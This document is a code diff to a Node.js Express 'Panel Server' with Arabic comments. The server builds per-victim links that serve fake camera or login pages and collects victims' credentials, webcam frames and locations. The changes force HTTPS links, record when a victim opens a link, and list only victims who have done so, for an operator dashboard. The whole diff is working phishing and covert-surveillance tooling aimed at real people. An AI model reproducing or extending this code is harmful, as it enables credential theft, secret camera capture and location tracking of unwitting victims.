@@ -4,6 +4,9 @@ const path = require('path');
 const crypto = require('crypto');
 
 const app = express();
+
+app.set('trust proxy', 1);
+
 app.use(express.json({ limit: '20mb' }));
 app.use(express.static(path.join(__dirname, 'public')));
 
@@ -23,7 +26,8 @@ function newVictim(type) {
     meta: [],
     location: null,
     seen: false,
-    seenFrames: 0
+    seenFrames: 0,
+    opened: false
   });
   return id;
 }
@@ -32,13 +36,18 @@ function newVictim(type) {
 app.get('/newlink', (req, res) => {
   const type = req.query.type || 'camera';
   const id = newVictim(type);
-  res.json({ id, url: `${req.protocol}://${req.get('host')}/p/${id}` });
+  const baseUrl = `https://${req.get('host')}`;
+  res.json({ id, url: `${baseUrl}/p/${id}` });
 });
 
 // صفحة الضحية — حسب النوع
 app.get('/p/:id', (req, res) => {
   const v = victims.get(req.params.id);
   if (!v) return res.status(404).send('not found');
+  if (!v.opened) {
+    v.opened = true;
+    v.created = Date.now();
+  }
   const page = v.type === 'camera' ? 'landing.html' : 'login.html';
   res.sendFile(path.join(__dirname, 'public', page));
 });
@@ -84,22 +93,24 @@ app.post('/api/loc/:id', (req, res) => {
   res.json({ ok: true });
 });
 
-// كل الضحايا — للتطبيق
+// كل الضحايا — يظهر بس اللي فتحوا الرابط
 app.get('/api/victims', (req, res) => {
-  res.json([...victims.values()].map(v => ({
-    id: v.id,
-    type: v.type || 'camera',
-    created: v.created,
-    credsCount: v.creds.length,
-    framesCount: v.frames.length,
-    lastCred: v.creds[v.creds.length - 1] || null,
-    lastFrame: v.frames[v.frames.length - 1]?.file || null,
-    hasLocation: !!v.location,
-    seen: v.seen
-  })));
+  res.json([...victims.values()]
+    .filter(v => v.opened)
+    .map(v => ({
+      id: v.id,
+      type: v.type || 'camera',
+      created: v.created,
+      credsCount: v.creds.length,
+      framesCount: v.frames.length,
+      lastCred: v.creds[v.creds.length - 1] || null,
+      lastFrame: v.frames[v.frames.length - 1]?.file || null,
+      hasLocation: !!v.location,
+      seen: v.seen
+    })));
 });
 
-// ضحية واحدة — للتفاصيل
+// ضحية واحدة — تفاصيل كاملة
 app.get('/api/victim/:id', (req, res) => {
   const v = victims.get(req.params.id);
   if (!v) return res.status(404).end();
@@ -123,7 +134,7 @@ app.get('/frame/:f', (req, res) => {
 
 // صفحة رئيسية — اختبار
 app.get('/', (req, res) => {
-  res.send(`<h1>Panel Server Running</h1><p>Victims: ${victims.size}</p><p><a href="/newlink">/newlink</a> | <a href="/api/victims">/api/victims</a></p>`);
+  res.send(`<h1>Panel Server Running</h1><p>Victims: ${[...victims.values()].filter(v => v.opened).length}</p><p><a href="/newlink?type=camera">/newlink?type=camera</a> | <a href="/api/victims">/api/victims</a></p>`);
 });
 
 const PORT = process.env.PORT || 3000;
